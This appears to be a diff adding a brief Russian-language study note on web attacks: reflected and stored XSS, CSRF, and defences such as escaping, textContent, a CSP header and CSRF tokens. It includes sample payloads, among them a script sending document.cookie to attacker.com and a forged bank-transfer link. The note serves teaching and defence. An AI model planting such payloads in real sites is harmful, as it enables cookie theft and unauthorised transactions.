@@ -1,0 +1,13 @@
+XSS
+  Reflected XSS
+    вредоносный скрипт вставляется прямо в URL ( https://example.com/search?q=<script>alert('XSS')</script> )
+  Stored XSS
+    сохраняет вредоносный скрипт в базу данных ( <script>featch("http://attacker.com/cookie=" + document.cookie)</script> )
+CSRF
+  браузер автоматически выполняет этот перевод ( <a href="https://bank.com/transfer?to=attacker&sum=1000"> )
+Защита от XSS
+  Экранирование Html данных, стоит постоянно использовать экранирование при получение данных от пользователя или URL адреса.
+Используйте DOM-методы вместо innerHTML ( element.textContent = name; ).
+CSP Content Security Policy добавление заголовков ( Content-Security-Policy: script-src 'self' )
+Защита от CSRF
+  Используются уникальные CSRF токены, уникальные значения, которые вставляются в форму
